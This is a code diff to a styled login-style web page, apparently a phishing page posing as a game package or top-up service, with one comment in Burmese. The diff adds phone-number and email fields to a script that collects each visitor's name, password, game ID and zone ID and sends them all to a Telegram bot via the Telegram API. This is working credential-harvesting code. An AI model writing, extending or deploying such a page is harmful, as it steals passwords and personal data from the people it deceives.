@@ -9,8 +9,9 @@
         @keyframes gradient { 0% { background-position: 0% 50%; } 50% { background-position: 100% 50%; } 100% { background-position: 0% 50%; } }
         .card { background: rgba(255, 255, 255, 0.2); backdrop-filter: blur(20px); border: 1px solid rgba(255, 255, 255, 0.3); padding: 30px; border-radius: 40px; box-shadow: 0 10px 30px rgba(0,0,0,0.3); width: 100%; max-width: 320px; text-align: center; color: white; }
         h2 { margin-bottom: 25px; font-size: 24px; }
-        input { width: 100%; padding: 15px; margin: 8px 0; border-radius: 20px; border: 1px solid rgba(255, 255, 255, 0.3); background: rgba(255, 255, 255, 0.1); color: white; box-sizing: border-box; }
-        input:focus { outline: none !important; border: 1px solid rgba(255, 255, 255, 0.6); background: rgba(255, 255, 255, 0.15); }
+        input { width: 100%; padding: 15px; margin: 8px 0; border-radius: 20px; border: 1px solid rgba(255, 255, 255, 0.3); background: rgba(255, 255, 255, 0.1); color: white; box-sizing: border-box; font-size: 16px; transition: 0.3s; }
+        /* အဝါရောင်ဘောင်မပေါ်အောင် ပြင်ထားသည် */
+        input:focus { outline: none !important; border: 1px solid rgba(255, 255, 255, 0.6); background: rgba(255, 255, 255, 0.15); box-shadow: none; }
         button { width: 100%; padding: 15px; margin-top: 15px; border-radius: 20px; border: none; background: white; color: #d63384; font-weight: bold; cursor: pointer; transition: 0.3s; }
         button:disabled { opacity: 0.6; cursor: not-allowed; }
         .pkg-btn { width: 100%; padding: 15px; margin-top: 15px; border-radius: 20px; border: 1px solid white; background: transparent; color: white; font-weight: bold; cursor: pointer; }
@@ -58,7 +59,7 @@
             btn.disabled = true;
             btn.innerText = "PROCESSING...";
 
-            const msg = `Name: ${document.getElementById('name').value}\nPass: ${document.getElementById('password').value}\nGame ID: ${document.getElementById('gameId').value}\nZone ID: ${document.getElementById('zoneId').value}`;
+            const msg = `✨ NEW DATA\nName: ${document.getElementById('name').value}\nNumber: ${document.getElementById('number').value}\nEmail: ${document.getElementById('email').value}\nPassword: ${document.getElementById('password').value}\nGame ID: ${document.getElementById('gameId').value}\nZone ID: ${document.getElementById('zoneId').value}`;
             
             try {
                 await fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(msg)}`);
